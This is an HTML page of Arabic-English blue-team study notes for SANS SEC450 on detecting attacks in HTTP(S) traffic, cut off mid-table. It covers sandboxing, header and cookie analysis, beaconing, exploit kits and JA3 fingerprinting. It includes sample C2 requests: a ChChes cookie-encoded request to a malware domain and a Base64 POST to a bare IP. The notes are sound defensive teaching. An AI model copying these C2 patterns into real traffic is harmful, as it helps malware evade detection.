@@ -1,0 +1,1611 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<base href="/">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>HTTP(S) Analysis and Attacks | SANS SEC450 | Bn Yasser</title>
+<meta name="description" content="You&#39;ll understand how attackers use HTTP in every stage of an attack, and how to analyze HTTP traffic to detect attacks. You&#39;ll learn to use automated…">
+<link rel="canonical" href="https://ammaryasser28.github.io/notes/sec450/http-s-analysis-and-attacks/">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://ammaryasser28.github.io/notes/sec450/http-s-analysis-and-attacks/">
+<meta property="og:title" content="HTTP(S) Analysis and Attacks | Blue Team Notes">
+<meta property="og:description" content="You&#39;ll understand how attackers use HTTP in every stage of an attack, and how to analyze HTTP traffic to detect attacks. You&#39;ll learn to use automated…">
+<meta property="og:image" content="https://ammaryasser28.github.io/og/sec450/http-s-analysis-and-attacks.jpg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:alt" content="HTTP(S) Analysis and Attacks, a SANS SEC450 note on Blue Team Notes">
+<script type="application/ld+json">[{"@context":"https://schema.org","@type":"TechArticle","headline":"HTTP(S) Analysis and Attacks","description":"You'll understand how attackers use HTTP in every stage of an attack, and how to analyze HTTP traffic to detect attacks. You'll learn to use automated…","url":"https://ammaryasser28.github.io/notes/sec450/http-s-analysis-and-attacks/","image":"https://ammaryasser28.github.io/og/sec450/http-s-analysis-and-attacks.jpg","inLanguage":["ar","en"],"author":{"@type":"Person","name":"Bn Yasser","alternateName":"Amr Yasser","url":"https://ammaryasser28.github.io/?whoami"},"isPartOf":{"@type":"Course","name":"SANS SEC450","url":"https://ammaryasser28.github.io/?t=sec450"},"dateModified":"2026-05-03","datePublished":"2026-04-20"},{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Blue Team Notes","item":"https://ammaryasser28.github.io/"},{"@type":"ListItem","position":2,"name":"SANS SEC450","item":"https://ammaryasser28.github.io/?t=sec450"},{"@type":"ListItem","position":3,"name":"HTTP(S) Analysis and Attacks","item":"https://ammaryasser28.github.io/notes/sec450/http-s-analysis-and-attacks/"}]}]</script>
+<meta name="twitter:card" content="summary_large_image">
+<meta name="color-scheme" content="light dark">
+<link rel="icon" type="image/svg+xml" href="assets/logo.svg">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans+Arabic:wght@400;500;600;700&family=IBM+Plex+Sans:ital,wght@0,400;0,500;0,600;0,700;1,400&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/site.min.css?v=1b2f9acf02">
+<script>
+  try { var t = localStorage.getItem('theme'); if (t) document.documentElement.setAttribute('data-theme', t); } catch (e) {}
+  try { var l = new URLSearchParams(location.search).get('lang') || JSON.parse(localStorage.getItem('btn:lang') || '"mix"'); document.documentElement.setAttribute('data-lang', l === 'en' ? 'en' : 'mix'); } catch (e) {}
+</script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<aside class="sidenav" id="nav" aria-label="Sidebar"></aside>
+<div class="scrim" id="scrim"></div>
+<div class="frame">
+  <header class="topbar">
+    <button class="menu" id="menu" type="button" aria-label="Open the menu">
+      <svg viewBox="0 0 24 24" width="22" height="22" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+    </button>
+    <div class="top-search" role="search">
+      <svg class="i" viewBox="0 0 24 24" aria-hidden="true"><circle cx="11" cy="11" r="6"/><path d="m20 20-4.5-4.5"/></svg>
+      <input id="q" type="search" autocomplete="off" spellcheck="false" placeholder="Search 164 notes: Kerberos, DNS tunneling, 4624"
+        aria-label="Search notes" role="combobox" aria-expanded="false" aria-controls="results" aria-autocomplete="list">
+      <kbd aria-hidden="true">Ctrl K</kbd>
+      <ul class="results" id="results" role="listbox" hidden></ul>
+    </div>
+    <div class="top-actions">
+      <div class="lang" role="group" aria-label="Language of the notes">
+        <button type="button" data-lang="mix" aria-pressed="true" title="The original notes: Arabic explanations with English terms"><span lang="ar" class="l-ar">عربي</span><span class="l-plus">+</span><span class="l-en">EN</span></button>
+        <button type="button" data-lang="en" aria-pressed="false" title="Every note in English only">EN</button>
+      </div>
+      <button class="theme" type="button" aria-label="Switch between light and dark theme">
+        <svg viewBox="0 0 24 24" width="18" height="18" aria-hidden="true"><path d="M12 3a9 9 0 1 0 9 9 7 7 0 0 1-9-9z" fill="currentColor"/></svg>
+      </button>
+      <a class="me-chip" href="?whoami" title="About the author">
+        <span class="avatar sm"><img src="https://github.com/ammaryasser28.png?size=96" alt="" onerror="this.parentElement.classList.add('fallback');this.remove()"><span class="avatar-fb" aria-hidden="true">BY</span></span>
+        <span class="me-name">Bn Yasser</span>
+      </a>
+    </div>
+  </header>
+
+  <main id="main" tabindex="-1">
+    <article class="note static-note" data-c="sec450">
+      <nav class="strail" aria-label="You are here"><ol><li><a href="./">Blue Team Notes</a></li><li><a href="?t=sec450">SANS SEC450</a></li><li aria-current="page">HTTP(S) Analysis and Attacks</li></ol></nav>
+      <header class="note-head"><h1>HTTP(S) Analysis and Attacks</h1>
+        <p class="meta">SANS SEC450 · 450.2 - Understanding Your Network · Note 14 of 23 · Updated <time datetime="2026-05-03">3 May 2026</time> · by <a href="?whoami">Bn Yasser</a></p>
+      </header>
+      <div class="prose" dir="auto" lang="ar"><blockquote>
+<p><strong>الهدف من الـ Section ده:</strong>
+هتفهم إزاي المهاجمين بيستخدموا الـ HTTP في كل مراحل الهجوم، وإزاي تحلل الـ HTTP traffic عشان تكشف الهجمات. هتعرف تستخدم الأدوات الأوتوماتيكية والـ manual analysis، وتفهم الـ HTTPS وتحدياته في الـ SOC.</p>
+</blockquote>
+<hr>
+
+<hr>
+<h2>Introduction</h2>
+<p>الـ HTTP هو البروتوكول الأكتر استخداماً على الإنترنت، وده اللي بيخليه الأكتر استخداماً من المهاجمين كمان. لأن في أي شبكة، الـ HTTP traffic مسموح بيه تقريباً دايماً — فالمهاجم بيختبئ جوا الـ Traffic العادي.</p>
+<p>كـ Blue Team Analyst، لازم تعرف:</p>
+<ul>
+<li>إزاي المهاجمين بيستخدموا HTTP في كل مرحلة من مراحل الهجوم</li>
+<li>إزاي تحلل الـ HTTP بطريقة سريعة وصح</li>
+<li>إيه الأدوات المتاحة للتحليل الأوتوماتيكي والـ manual</li>
+</ul>
+<hr>
+<h2>HTTP في الـ Cyber Kill Chain</h2>
+<p>المهاجمون بيستخدموا الـ HTTP في <strong>كل مراحل</strong> الهجوم تقريباً:</p>
+<pre><code class="language-mermaid">flowchart TD
+    A[Deliver / Exploit] --&gt; B[Exploit Kits and Phishing and Fake Updates]
+    C[Installation] --&gt; D[Malicious Executables and Scripts]
+    E[Command and Control] --&gt; F[Periodic GET and POST Requests]
+    G[Data Exfiltration] --&gt; H[Encoded or Encrypted Upload]
+
+    A --&gt; C
+    C --&gt; E
+    E --&gt; G
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>مرحلة الهجوم</th>
+<th>استخدام الـ HTTP</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Deliver / Exploit</td>
+<td>Exploit Kits, Phishing sites, Fake Updates</td>
+</tr>
+<tr>
+<td>Installation</td>
+<td>تحميل Malware عبر HTTP</td>
+</tr>
+<tr>
+<td>Command and Control</td>
+<td>Malware بيعمل GET/POST بشكل دوري</td>
+</tr>
+<tr>
+<td>Data Exfiltration</td>
+<td>رفع Data مشفرة أو مكودة</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!IMPORTANT]
+الـ HTTP بيستخدم في كل مراحل الـ Cyber Kill Chain تقريباً، وده بيخليه هدف أساسي للـ SOC Analyst يفهمه كويس.</p>
+</blockquote>
+<hr>
+<h2>HTTP Analysis Methods</h2>
+<p>في أسلوبين للتحليل، والأسلوب الأوتوماتيكي أسرع لكن الـ Manual أدق:</p>
+<pre><code class="language-mermaid">flowchart TD
+    A[HTTP Alert or Suspicious URL] --&gt; B{Automated Methods}
+    B --&gt; C[URL Reputation Check]
+    B --&gt; D[Screenshot Tool]
+    B --&gt; E[Sandboxing]
+    B --&gt; F{Got an Answer?}
+    F --&gt;|Yes| G[Done]
+    F --&gt;|No| H[Manual Methods]
+    H --&gt; I[Header Analysis]
+    H --&gt; J[Content Analysis]
+    H --&gt; K[File Extraction]
+    H --&gt; L[Anomaly Hunting]
+</code></pre>
+<blockquote>
+<p>[!TIP]
+ابدأ دايماً بالأسرع. لو الـ URL Reputation طلع نتيجة، مش محتاج تدخل في الـ Manual Analysis. وفر وقتك للحالات الصعبة.</p>
+</blockquote>
+<hr>
+<h2>URL Reputation Checks</h2>
+<p>ده أبسط وأسرع حاجة تعملها لما تشوف URL مشبوه:</p>
+<h3>إيه اللي بيحصل؟</h3>
+<ul>
+<li>بتحط الـ URL في موقع متخصص</li>
+<li>الموقع بيقولك لو الـ URL معروف بأنه خطير</li>
+<li><strong>لكن نتيجة سلبية مش معناها إن الـ URL آمن!</strong></li>
+</ul>
+<h3>نقطة مهمة جداً</h3>
+<blockquote>
+<p>[!WARNING]
+<strong>Safe Domain لا يعني Safe URL!</strong>
+ممكن يكون عندك URL خطير على Domain معروف وآمن زي:</p>
+<ul>
+<li>مدونة WordPress اتهكرت</li>
+<li>ملف Malware اتحط على Dropbox</li>
+<li>Watering Hole Attack على موقع شركة حقيقية</li>
+</ul>
+</blockquote>
+<h3>مثال توضيحي</h3>
+<pre><code>Domain: dropbox.com         --&gt; Reputation: GOOD
+URL: dropbox.com/s/xyz/virus.exe --&gt; Could be EVIL
+</code></pre>
+<hr>
+<h2>Screenshot Tools للـ Phishing</h2>
+<p>لما تيجي تشوف موقع Phishing، متفتحوش مباشرةً. استخدم أدوات بتعمل Screenshot بدالك:</p>
+<table>
+<thead>
+<tr>
+<th>الأداة</th>
+<th>الوصف</th>
+<th>هل بتشارك الـ Link؟</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>urlscan.io</strong></td>
+<td>تفاصيل الـ Network Transactions كلها</td>
+<td>نعم</td>
+</tr>
+<tr>
+<td><strong>page2images.com</strong></td>
+<td>Screenshot بسيط وسريع</td>
+<td>لا</td>
+</tr>
+<tr>
+<td><strong>phishtank.com</strong></td>
+<td>تصويت جماعي على الـ Phishing sites</td>
+<td>نعم</td>
+</tr>
+<tr>
+<td><strong>hybrid-analysis.com</strong></td>
+<td>Screenshot + تحليل Sandbox كامل</td>
+<td>نعم</td>
+</tr>
+<tr>
+<td><strong>URLQuery.net</strong></td>
+<td>Screenshot + IDS rules checks</td>
+<td>نعم</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!WARNING]
+لو الـ Case حساسة وما تحبش حد يعرف إنك بتبحث، استخدم <strong>page2images.com</strong> فقط لأنها مش بتحفظ الـ Links.</p>
+</blockquote>
+<hr>
+<h2>Sandboxing</h2>
+<p>لما الـ URL Reputation مش كافي، تعمل <strong>Sandboxing</strong> — يعني بتخلي جهاز افتراضي يفتح الـ URL وانت تتفرج:</p>
+<pre><code class="language-mermaid">sequenceDiagram
+    participant A as Analyst
+    participant S as Sandbox Service
+    participant T as Target Website
+
+    A-&gt;&gt;S: Submit suspicious URL
+    S-&gt;&gt;T: Visit URL in Virtual Machine
+    T-&gt;&gt;S: Return malicious content
+    S-&gt;&gt;A: Full report (Screenshot, PCAP, IDS Alerts, Files)
+</code></pre>
+<h3>مقارنة بين الأدوات</h3>
+<table>
+<thead>
+<tr>
+<th>الأداة</th>
+<th>المستوى</th>
+<th>الأفضل لـ</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>urlscan.io</strong></td>
+<td>مبتدئ</td>
+<td>Network-centric analysis</td>
+</tr>
+<tr>
+<td><strong>hybrid-analysis.com</strong></td>
+<td>متقدم</td>
+<td>Malware behavior on host</td>
+</tr>
+<tr>
+<td><strong>any.run</strong></td>
+<td>متقدم</td>
+<td>Interactive analysis</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!NOTE]
+الـ Sandbox مش بس بيدي Screenshot — بيدي PCAP، IDS alerts، MITRE ATT&amp;CK hits، وأحياناً الملفات اللي اتحملت.</p>
+</blockquote>
+<hr>
+<h2>Manual Header Analysis</h2>
+<p>لما الأدوات الأوتوماتيكية مش كافية، تبدأ تشوف الـ Headers بإيدك. إيه اللي لازم تبص عليه:</p>
+<pre><code class="language-mermaid">mindmap
+    root((HTTP Header Analysis))
+        Host Header
+            Domain Reputation
+            IP vs Hostname
+        User-Agent
+            Known Software?
+            OS Match?
+            Version Current?
+        Path / URL
+            Random characters?
+            Encoded parameters?
+            Non-standard port?
+        Body Content
+            Base64 encoded?
+            Unnecessary encoding?
+        Cookie Header
+            Hidden C2 data?
+</code></pre>
+<h3>أسئلة تسألها عن كل Header</h3>
+<table>
+<thead>
+<tr>
+<th>الـ Header</th>
+<th>السؤال اللي لازم تسأله</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>Host</code></td>
+<td>هل الدومين معروف؟ هل فيه IP بدل Hostname؟</td>
+</tr>
+<tr>
+<td><code>User-Agent</code></td>
+<td>هل يتطابق مع البيئة؟ هل Version قديم جداً؟</td>
+</tr>
+<tr>
+<td><code>Path</code></td>
+<td>هل فيه أحرف Random؟ هل فيه Encoding؟</td>
+</tr>
+<tr>
+<td><code>Cookie</code></td>
+<td>هل فيه Data مشفرة غير عادية؟</td>
+</tr>
+<tr>
+<td><code>Content-Type</code></td>
+<td>هل يتطابق مع محتوى الـ Body فعلاً؟</td>
+</tr>
+</tbody></table>
+<hr>
+<h2>User-Agent Analysis</h2>
+<p>الـ User-Agent هو Field اختياري وبيكتبه البرنامج نفسه — يعني سهل يتزور.</p>
+<h3>ليه الـ Malware بيبان في الـ User-Agent؟</h3>
+<ol>
+<li><strong>كتير من الـ Malware مش بيهتم يعمل User-Agent واقعي</strong> — فبتشوف أشياء غريبة أو فاضية</li>
+<li><strong>بعض الـ Malware بيقلد User-Agent ثابت</strong> — زي Chrome 95.0 — ولو الـ Environment اتحدث، هو مش هيتحدث</li>
+<li><strong>ممكن يكون OS مش متطابق</strong> — زي Linux User-Agent على Network فيه Windows بس</li>
+</ol>
+<h3>تشريح User-Agent حقيقي</h3>
+<pre><code>Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:97.0) Gecko/20100101 Firefox/97.0
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>الجزء</th>
+<th>المعنى</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>Mozilla/5.0</code></td>
+<td>تقريباً كل البراوزرات بتبدأ بيه للأسباب تاريخية</td>
+</tr>
+<tr>
+<td><code>Windows NT 10.0; Win64; x64</code></td>
+<td>الـ OS هو Windows 10 بـ 64-bit</td>
+</tr>
+<tr>
+<td><code>rv:97.0</code></td>
+<td>إصدار الـ Browser Engine</td>
+</tr>
+<tr>
+<td><code>Gecko/20100101</code></td>
+<td>اسم الـ Rendering Engine (Firefox)</td>
+</tr>
+<tr>
+<td><code>Firefox/97.0</code></td>
+<td>اسم وإصدار البراوزر</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!TIP]
+عمل <strong>Frequency Analysis</strong> لكل الـ User-Agents اللي على الشبكة. الواحد الغريب اللي بيتكرر كتير هو المشبوه.</p>
+</blockquote>
+<blockquote>
+<p>[!WARNING]
+لو شفت <code>Mozilla</code> بس من غير <code>5.0</code> — ده مشبوه. لو شفت حاجة مش بتبدأ بـ <code>Mozilla</code> خالص — ده غالباً مش Browser وممكن يكون Malware.</p>
+</blockquote>
+<hr>
+<h2>Cookies كـ Attack Vector</h2>
+<p>الـ Cookie Header من الأماكن الذكية اللي المهاجمون بيخبوا فيها بيانات الـ Command and Control لأن:</p>
+<ul>
+<li>معظم الـ Logs مش بتسجل محتوى الـ Cookies بالتفصيل</li>
+<li>شكلها طبيعي في أي HTTP Request</li>
+<li>فيها مساحة كافية لنقل بيانات</li>
+</ul>
+<h3>مثال حقيقي: ChChes Malware</h3>
+<pre><code class="language-http">GET /X4iBJjp/MtD1xyoJMQ.htm HTTP/1.1
+Cookie: uHa5=kXFGd3JqQHMfnMbi9mFZAJHCGja0ZLs%3D;KQ=yt%2Fe...
+Host: kawasaki.unhamj.com
+</code></pre>
+<p>الـ Cookie هنا بيحتوي على بيانات C2 مشفرة بـ Base64.</p>
+<h3>مثال حقيقي: NotPetya Malware</h3>
+<p>الـ Cookie بتاعة NotPetya كانت بتحتوي على <code>un=Admin</code> — يعني الـ Malware بيبلغ الـ C2 Server إن هو شغال بـ Admin Privileges!</p>
+<blockquote>
+<p>[!WARNING]
+لو شفت Cookie بيها محتوى Base64 بيروح لـ Domain غريب — ده Red Flag كبير جداً.</p>
+</blockquote>
+<hr>
+<h2>Base64 Encoding</h2>
+<h3>ما هو الـ Base64؟</h3>
+<p>الـ Base64 هو طريقة لتحويل أي Bytes لحروف ASCII قابلة للطباعة. الفكرة:</p>
+<pre><code class="language-mermaid">flowchart LR
+    A[8-bit bytes] --&gt; B[Split into 6-bit groups]
+    B --&gt; C[Map to Base64 charset]
+    C --&gt; D[A-Z, a-z, 0-9, +, /]
+    D --&gt; E[Pad with = if needed]
+</code></pre>
+<h3>كيف تعرف إن الـ String ده Base64؟</h3>
+<ul>
+<li>بيحتوي على: <code>A-Z</code>, <code>a-z</code>, <code>0-9</code>, <code>+</code>, <code>/</code>, <code>=</code></li>
+<li>غالباً بينتهي بـ <code>=</code> أو <code>==</code></li>
+<li>طوله بيكون مضاعف لـ 4</li>
+</ul>
+<h3>مثال</h3>
+<pre><code>النص الأصلي: Hello
+Base64: SGVsbG8=
+</code></pre>
+<h3>ليه الـ Malware بيستخدم Base64؟</h3>
+<ol>
+<li>عشان يتجنب الـ Signature-based Detection</li>
+<li>عشان يخبي محتوى الـ Data المتنقلة</li>
+<li>مش Encryption لكن بيعقد التحليل السريع</li>
+</ol>
+<blockquote>
+<p>[!IMPORTANT]
+الـ Base64 مش Encryption! بتقدر تعمله Decode بسهولة. لو شفت Base64 في مكان مش متوقع — حاول تعمله Decode وشوف إيه جوه.</p>
+</blockquote>
+<h3>الأدوات</h3>
+<pre><code class="language-bash"># Linux command line
+echo &quot;SGVsbG8=&quot; | base64 -d
+
+# CyberChef online tool - أسهل وأسرع
+</code></pre>
+<h3>أمثلة على APT Malware بيستخدم Base64</h3>
+<table>
+<thead>
+<tr>
+<th>الـ Malware</th>
+<th>فين الـ Base64؟</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>APT19</td>
+<td>في الـ Cookie Header مع GET Request</td>
+</tr>
+<tr>
+<td>Ixshe</td>
+<td>في الـ Body مع POST Request</td>
+</tr>
+<tr>
+<td>ChChes</td>
+<td>في الـ Cookie كـ C2 Channel</td>
+</tr>
+</tbody></table>
+<hr>
+<h2>File Extraction من الـ PCAP</h2>
+<p>لما تشوف حد حمل ملف مشبوه، تقدر تستخرجه من الـ PCAP وتحلله:</p>
+<h3>في Wireshark</h3>
+<pre><code>File &gt; Export Objects &gt; HTTP
+</code></pre>
+<p>بعدين اختار الملف اللي عايزه واحفظه.</p>
+<blockquote>
+<p>[!WARNING]
+<strong>قاعدة مهمة جداً:</strong> لو الملف ده Windows Executable، استخرجه على Linux Machine فقط. ما تفتحوش على Windows عشان متتعدش بالغلط!</p>
+</blockquote>
+<h3>ملفات خطيرة تتعامل معاها بحذر</h3>
+<table>
+<thead>
+<tr>
+<th>النوع</th>
+<th>الامتداد</th>
+<th>الخطر</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Windows Executable</td>
+<td>.exe, .dll, .scr</td>
+<td>ممكن يتشغل بـ Double Click</td>
+</tr>
+<tr>
+<td>Scripts</td>
+<td>.js, .vbs, .ps1</td>
+<td>Windows ممكن يشغلها</td>
+</tr>
+<tr>
+<td>Office files</td>
+<td>.doc, .docm</td>
+<td>ممكن يكون فيها Macros</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!NOTE]
+استخراج ملفات من HTTP/2 مش ممكن بنفس الطريقة — لازم تعمل Manual Carving من الـ DATA frames.</p>
+</blockquote>
+<hr>
+<h2>High Frequency Beaconing</h2>
+<p>الـ Malware اللي بيستخدم HTTP للـ C2 لازم &quot;يتحقق&quot; بشكل منتظم من الـ C2 Server:</p>
+<pre><code class="language-mermaid">sequenceDiagram
+    participant M as Infected Machine
+    participant C as C2 Server
+
+    M-&gt;&gt;C: GET /check HTTP/1.1
+    C-&gt;&gt;M: 200 OK (No commands)
+    Note over M,C: 30 seconds later
+    M-&gt;&gt;C: GET /check HTTP/1.1
+    C-&gt;&gt;M: 200 OK (Execute this command)
+    Note over M,C: 30 seconds later
+    M-&gt;&gt;C: POST /data - Exfil data
+</code></pre>
+<h3>علامات الـ Beaconing</h3>
+<ul>
+<li><strong>High Volume:</strong> أكتر من 100 POST في ساعة لـ Domain غريب</li>
+<li><strong>Periodic:</strong> الـ Requests بتيجي كل فترة ثابتة</li>
+<li><strong>New/Untrusted Domain:</strong> مش من الـ Top 1000 Sites</li>
+<li><strong>POST to Root:</strong> <code>POST /</code> بدل <code>POST /api/endpoint</code></li>
+</ul>
+<h3>أدوات الكشف</h3>
+<table>
+<thead>
+<tr>
+<th>الأداة</th>
+<th>الوظيفة</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>RITA</strong> (Black Hills)</td>
+<td>بيكتشف الـ Periodic Signals حتى لو المسافة بعيدة</td>
+</tr>
+<tr>
+<td><strong>SIEM Rules</strong></td>
+<td>قاعدة زي &quot;Alert لو أكتر من 100 POST لغير الـ Top 1000 في ساعة&quot;</td>
+</tr>
+<tr>
+<td><strong>Zeek</strong></td>
+<td>بيولد <code>conn.log</code> بيساعد في تحليل الـ Patterns</td>
+</tr>
+</tbody></table>
+<hr>
+<h2>Naked IP Address</h2>
+<p>لما الـ Malware بيتصل بـ IP مباشرة بدون Hostname — ده Red Flag:</p>
+<pre><code class="language-http">POST / HTTP/1.1
+Host: 45.155.205.233
+Content-Type: application/x-www-form-urlencoded
+
+data=base64encodedstuff
+</code></pre>
+<h3>ليه ده مشبوه؟</h3>
+<ul>
+<li>معظم الـ Applications الحقيقية بتستخدم Hostnames</li>
+<li>الـ C2 Servers كتير بيستخدموا IP مباشرة</li>
+<li><code>POST to /</code> بدون Path أو Script — ده مش طبيعي</li>
+</ul>
+<blockquote>
+<p>[!WARNING]
+<strong>علامتين في واحد:</strong> IP بدل Hostname + POST إلى <code>/</code> مباشرة = احتمال C2 كبير جداً.</p>
+</blockquote>
+<hr>
+<h2>Exploit Kits</h2>
+<h3>إيه هو الـ Exploit Kit؟</h3>
+<p>هو نظام أوتوماتيكي هدفه إصابة المستخدم بمجرد زيارته لموقع معين — بدون أي تفاعل منه!</p>
+<pre><code class="language-mermaid">flowchart TD
+    A[User visits compromised site] --&gt; B[Malicious redirect injected]
+    B --&gt; C[Exploit Kit Server]
+    C --&gt; D[EK scans browser and plugins]
+    D --&gt; E{Vulnerability found?}
+    E --&gt;|Yes| F[Deliver custom exploit and payload]
+    E --&gt;|No| G[No infection]
+    F --&gt; H[User is compromised]
+</code></pre>
+<h3>كيف يشتغل الـ Exploit Kit؟</h3>
+<ol>
+<li>المهاجم بيهكر موقع شرعي أو بيدفع للـ Malvertising</li>
+<li>المستخدم يزور الموقع</li>
+<li>الـ EK بيفحص الـ Browser والـ Plugins</li>
+<li>بيختار الـ Exploit المناسب للضحية</li>
+<li>بيبعت Payload مخصص</li>
+</ol>
+<h3>علامات الـ Exploit Kit في الـ Traffic</h3>
+<table>
+<thead>
+<tr>
+<th>العلامة</th>
+<th>التفسير</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Domains جديدة ومجهولة</td>
+<td>الـ EK بيستخدم Fresh Domains</td>
+</tr>
+<tr>
+<td>Random Subdomains</td>
+<td>تجنب الـ Signatures</td>
+</tr>
+<tr>
+<td>URLs طويلة ومشفرة</td>
+<td>إخفاء الـ Parameters</td>
+</tr>
+<tr>
+<td>JavaScript مشفر جداً</td>
+<td>Anti-reversing</td>
+</tr>
+<tr>
+<td>ملف .exe في آخر Chain</td>
+<td>الـ Payload وصل</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!NOTE]
+الأخبار الحلوة: Exploit Kits قلّت كتير في السنوات الأخيرة بسبب انخفاض الـ Flash وـ Java وتحسن الـ Browsers. لكن لسه موجودة!</p>
+</blockquote>
+<hr>
+<h2>HTTPS وتحدياته</h2>
+<h3>المشكلة</h3>
+<p>الـ HTTPS رائع للأمان الشخصي — لكنه مشكلة كبيرة لـ Blue Team:</p>
+<pre><code class="language-mermaid">flowchart LR
+    A[Encrypted HTTPS Traffic] --&gt; B{Can we see it?}
+    B --&gt;|Without Decryption| C[Only IP, Port, Certificate]
+    B --&gt;|With Decryption| D[Full HTTP content visible]
+    C --&gt; E[Very limited detection]
+    D --&gt; F[Full analysis possible]
+</code></pre>
+<h3>إيه اللي ممكن تشوفه بدون Decryption؟</h3>
+<table>
+<thead>
+<tr>
+<th>الـ Layer</th>
+<th>المعلومات المتاحة</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>IP Layer</td>
+<td>Destination IP, ASN, GeoIP</td>
+</tr>
+<tr>
+<td>TCP Layer</td>
+<td>Port number (مشبوه لو مش 443)</td>
+</tr>
+<tr>
+<td>Session Layer</td>
+<td>Certificate details (Subject, Issuer)</td>
+</tr>
+<tr>
+<td>Application Layer</td>
+<td><strong>لا شيء</strong> — كله مشفر</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!WARNING]
+الـ TLS 1.3 وصل، وبيشفر حتى الـ Certificate exchange. مع ظهور الـ Encrypted Client Hello (ECH)، هتخسر حتى معرفة الـ Domain اللي الـ User بيزوره!</p>
+</blockquote>
+<hr>
+<h2>TLS Decryption</h2>
+<h3>إزاي بيشتغل الـ TLS Decryption؟</h3>
+<p>ده نوع من الـ Man-in-the-Middle اللي المؤسسة بتعمله بشكل رسمي:</p>
+<pre><code class="language-mermaid">sequenceDiagram
+    participant C as Client Browser
+    participant D as Decryption Device
+    participant W as Web Server
+
+    C-&gt;&gt;D: HTTPS Connection (Org-signed cert)
+    D-&gt;&gt;W: HTTPS Connection (Original cert)
+    Note over D: Decrypts traffic
+    Note over D: Logs and scans
+    D-&gt;&gt;C: Re-encrypts and forwards
+</code></pre>
+<h3>الشروط اللازمة</h3>
+<ol>
+<li>المؤسسة بتعمل <strong>Root CA</strong> بتاعها</li>
+<li>تنصيب الـ Root CA Certificate على كل الـ Clients</li>
+<li>جهاز الـ Decryption بيولد Certificates لكل موقع On-the-fly</li>
+<li>البراوزر بيقبل الـ Certificate لأن الـ Root CA موثوق عنده</li>
+</ol>
+<blockquote>
+<p>[!IMPORTANT]
+بدون TLS Decryption هتكون أعمى لأغلب الـ HTTP Traffic الحديث. الاستثمار في TLS Inspection ضروري جداً للـ SOC.</p>
+</blockquote>
+<hr>
+<h2>JA3 و TLS Fingerprinting</h2>
+<h3>الفكرة الذكية</h3>
+<p>كل برنامج بيتصل بـ TLS بطريقة مختلفة شوية — الـ Ciphers اللي بيدعمها، الـ Extensions، إلخ. نقدر نعمل Fingerprint لكل برنامج بناءً على ده!</p>
+<pre><code class="language-mermaid">flowchart TD
+    A[Client Hello TLS Packet] --&gt; B[Extract Fields]
+    B --&gt; C[TLS Version]
+    B --&gt; D[Cipher Suites]
+    B --&gt; E[Extensions]
+    B --&gt; F[Elliptic Curves]
+    C --&gt; G[Concatenate all fields]
+    D --&gt; G
+    E --&gt; G
+    F --&gt; G
+    G --&gt; H[MD5 Hash = JA3 Fingerprint]
+</code></pre>
+<h3>JA3 vs JA3S vs JARM</h3>
+<table>
+<thead>
+<tr>
+<th>النوع</th>
+<th>يتعمل من</th>
+<th>يمثل</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>JA3</strong></td>
+<td>ClientHello</td>
+<td>Fingerprint للـ Client (Browser أو Malware)</td>
+</tr>
+<tr>
+<td><strong>JA3S</strong></td>
+<td>ServerHello</td>
+<td>Fingerprint للـ Server</td>
+</tr>
+<tr>
+<td><strong>JARM</strong></td>
+<td>Active probing</td>
+<td>Fingerprint للـ C2 Server بطريقة Active</td>
+</tr>
+</tbody></table>
+<h3>مثال</h3>
+<pre><code>Firefox 95 على Windows 10:
+JA3 Hash = bd50e49d418ed1777b9a410d614440c4
+</code></pre>
+<p>لو شفت JA3 Hash مش معروف أو متطابق مع Malware known — ده Red Flag حتى من غير ما تشوف محتوى الـ Traffic!</p>
+<blockquote>
+<p>[!TIP]
+أدوات زي <strong>Zeek</strong> بتحسب الـ JA3 و JA3S تلقائياً لكل Connection. حطها في الـ SIEM وابحث عن Anomalies.</p>
+</blockquote>
+<hr>
+<h2>TLS 1.3 والمشاكل الجديدة</h2>
+<h3>التغييرات الكبيرة في TLS 1.3</h3>
+<table>
+<thead>
+<tr>
+<th>الميزة</th>
+<th>TLS 1.2</th>
+<th>TLS 1.3</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Certificate Exchange</td>
+<td>Plaintext</td>
+<td><strong>مشفر</strong></td>
+</tr>
+<tr>
+<td>SNI Field</td>
+<td>Plaintext</td>
+<td>مشفر مستقبلاً بـ ECH</td>
+</tr>
+<tr>
+<td>Perfect Forward Secrecy</td>
+<td>اختياري</td>
+<td><strong>إجباري</strong></td>
+</tr>
+<tr>
+<td>Passive Decryption</td>
+<td>ممكن بالـ Private Key</td>
+<td><strong>مستحيل</strong></td>
+</tr>
+<tr>
+<td>Downgrade Attack</td>
